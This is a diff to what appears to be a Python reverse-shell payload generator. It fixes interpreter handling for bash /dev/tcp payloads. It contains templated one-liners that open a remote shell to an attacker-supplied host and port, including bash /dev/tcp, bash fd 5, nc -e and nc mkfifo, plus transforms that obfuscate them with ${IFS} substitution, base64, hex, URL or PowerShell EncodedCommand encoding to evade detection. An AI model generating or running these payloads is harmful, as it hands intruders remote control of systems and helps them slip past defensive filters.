@@ -51,7 +51,8 @@ def ps_script(lhost: str, lport) -> str:
 def reverse_payloads(lhost: str, lport, shell: str = "/bin/sh") -> list[tuple[str, str]]:
     h, p, s = lhost, lport, shell
     return [
-        ("bash /dev/tcp", f"{s} -i >& /dev/tcp/{h}/{p} 0>&1"),
+        # /dev/tcp and >& are bash-only, so this one is always bash regardless of SHELL.
+        ("bash /dev/tcp", f"bash -i >& /dev/tcp/{h}/{p} 0>&1"),
         ("bash (fd 5)", f"bash -i 5<> /dev/tcp/{h}/{p} 0<&5 1>&5 2>&5"),
         ("nc -e", f"nc {h} {p} -e {s}"),
         ("nc (mkfifo)",
@@ -155,13 +156,15 @@ def transform(label: str, payload: str, lhost: str, lport,
     PowerShell gets its native -EncodedCommand for base64 and is left out of the
     shell-only ${IFS}/hex transforms."""
     is_ps = label == "powershell"
+    # bash-only payloads must be decoded-and-run by bash, not the /bin/sh default.
+    interp = "bash" if label.startswith("bash") else "sh"
     out = payload
     if obfuscate and not is_ps:
         out = ifs_obfuscate(out)
     if encode == "base64":
-        out = ps_encoded(ps_script(lhost, lport)) if is_ps else b64_wrap(out)
+        out = ps_encoded(ps_script(lhost, lport)) if is_ps else b64_wrap(out, interp)
     elif encode == "hex" and not is_ps:
-        out = hex_wrap(out)
+        out = hex_wrap(out, interp)
     elif encode == "url":
         out = url_wrap(out)
     return out
